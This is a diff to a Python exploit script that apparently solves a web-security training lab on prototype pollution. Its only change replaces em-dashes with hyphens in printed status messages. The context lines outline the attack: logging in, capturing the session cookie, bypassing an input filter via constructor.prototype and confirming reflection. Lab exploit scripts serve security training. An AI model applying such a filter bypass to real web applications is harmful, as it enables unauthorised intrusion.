@@ -99,7 +99,7 @@ def main():
     print(f"[*] Login → {res.status_code}")
     print(f"[*] Session cookie: {exploit.get_session_cookie()}")
 
-    print("\n[*] STEP 2: Bypass filter with constructor.prototype — confirm reflection")
+    print("\n[*] STEP 2: Bypass filter with constructor.prototype - confirm reflection")
     res, reflected = exploit.confirm_prototype_pollution_reflection("payload")
     print(f"[*] Change address → {res.status_code}")
     print(f"[*] Reflected 'payload' in response: {reflected}")
@@ -123,7 +123,7 @@ def main():
     if exploit.check_solved():
         print("[+] Solved lab!")
     else:
-        print("[!] check_solved() failed — likely no session cookie (expected)")
+        print("[!] check_solved() failed - likely no session cookie (expected)")
         print(f"    Open in browser: {exploit.url}")
 
 
